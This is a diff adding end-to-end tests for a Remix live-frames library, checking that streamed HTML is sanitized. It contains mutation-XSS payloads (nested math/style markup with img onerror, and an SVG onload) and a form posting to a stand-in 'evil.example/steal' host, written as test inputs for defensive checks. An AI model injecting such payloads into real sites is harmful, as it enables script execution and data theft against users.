@@ -218,4 +218,115 @@ describe('remix-live-frames E2E (Chromium hydration, multiplexing, reconnect, re
       assert.equal(app.pubSub.getSubscriberCount?.('toggle'), 1)
     })
   })
+
+  it('never executes script from mutation-XSS payloads, on elements or <Frame>', async (t) => {
+    let app = createE2eFixtureApp()
+    let server = await createTestServer(app.router.fetch)
+    let page = await t.serve({
+      baseUrl: server.baseUrl,
+      async close() {
+        await app.close()
+        await server.close()
+      },
+    })
+    // Markup that changes meaning when serialized and parsed a second time.
+    let payloads = [
+      '<math><mtext><table><mglyph><style><img src=x onerror="window.__mxss=1">',
+      '<form><math><mtext></form><form><mglyph><style></math><img src onerror=window.__mxss=2>',
+    ]
+
+    await page.goto('/multiplex')
+    await page.locator('[data-hydrated="multiplex"]').waitFor()
+    await t.waitFor(() => assert.equal(app.pubSub.getSubscriberCount?.('beta'), 1))
+    for (let payload of payloads) {
+      await app.broker.publishUnsafeHtml('beta', 'panel-b', payload, { mode: 'append' })
+    }
+    await app.broker.publishUnsafeHtml('beta', 'panel-b', '<li>done</li>', { mode: 'append' })
+    await page.locator('#panel-b >> text=done').waitFor()
+    await new Promise((resolve) => setTimeout(resolve, 500))
+    assert.equal(await page.evaluate(() => (window as { __mxss?: number }).__mxss), undefined)
+
+    await page.goto('/resync')
+    await page.locator('[data-hydrated="resync"]').waitFor()
+    await t.waitFor(() => assert.equal(app.pubSub.getSubscriberCount?.('status'), 1))
+    for (let payload of payloads) {
+      await app.broker.publishUnsafeHtml('status', 'status-frame', payload, { mode: 'replace' })
+      await new Promise((resolve) => setTimeout(resolve, 500))
+      assert.equal(await page.evaluate(() => (window as { __mxss?: number }).__mxss), undefined)
+    }
+  })
+
+  async function openList(t: any) {
+    let app = createE2eFixtureApp()
+    let server = await createTestServer(app.router.fetch)
+    let page = await t.serve({
+      baseUrl: server.baseUrl,
+      async close() {
+        await app.close()
+        await server.close()
+      },
+    })
+    await page.goto('/doc')
+    await page.locator('[data-hydrated="doc"]').waitFor()
+    await t.waitFor(() => assert.equal(app.pubSub.getSubscriberCount?.('doc'), 1))
+    return { app, page }
+  }
+
+  it('does not duplicate appended items when the <Frame> reloads', async (t) => {
+    let { app, page } = await openList(t)
+    let add = async (item: string) => {
+      app.docItems.push(item)
+      await app.broker.publishUnsafeHtml('doc', 'doc', `<li>${item}</li>`, { mode: 'append' })
+    }
+    let items = () => page.locator('#doc li').allInnerTexts()
+
+    await add('two')
+    await t.waitFor(async () => assert.deepEqual(await items(), ['one', 'two']))
+    for (let round = 0; round < 2; round++) {
+      await page.locator('#reload').click()
+      await new Promise((resolve) => setTimeout(resolve, 400))
+      assert.deepEqual(await items(), ['one', 'two'])
+    }
+    await add('three')
+    await t.waitFor(async () => assert.deepEqual(await items(), ['one', 'two', 'three']))
+  })
+
+  it('appends into <svg> with the SVG namespace, still sanitized', async (t) => {
+    let { app, page } = await openList(t)
+    await app.broker.publishUnsafeHtml(
+      'doc',
+      'chart',
+      '<circle r="5" cx="10" cy="10" onload="window.__svg=1"></circle><style><img src=x onerror="window.__svg=2"></style>',
+      { mode: 'append' },
+    )
+    await page.locator('#chart circle').waitFor({ state: 'attached' })
+    await new Promise((resolve) => setTimeout(resolve, 300))
+
+    let namespace = await page.evaluate(() => document.querySelector('#chart circle')!.namespaceURI)
+    assert.equal(namespace, 'http://www.w3.org/2000/svg')
+    assert.equal(await page.evaluate(() => (window as { __svg?: number }).__svg), undefined)
+    assert.equal(await page.locator('#chart img, #chart [onload]').count(), 0)
+  })
+
+  it('removes link and foreign form targets, and keeps <style> for Remix css()', async (t) => {
+    let { app, page } = await openList(t)
+    await app.broker.publishUnsafeHtml(
+      'doc',
+      'markup',
+      [
+        '<style>.kept{color:red}</style>',
+        '<link rel="stylesheet" href="https://evil.example/x.css">',
+        '<form id="away" action="https://evil.example/steal"><button formaction="//evil.example/b">x</button></form>',
+        '<form id="home" action="/messages"></form>',
+      ].join(''),
+      { mode: 'append' },
+    )
+    await page.locator('#home').waitFor({ state: 'attached' })
+
+    assert.equal(await page.locator('#markup link').count(), 0)
+    assert.equal(await page.locator('#markup style').count(), 1)
+    assert.equal(await page.locator('#away').getAttribute('action'), null)
+    assert.equal(await page.locator('#away button').getAttribute('formaction'), null)
+    assert.equal(await page.locator('#home').getAttribute('action'), '/messages')
+  })
 })
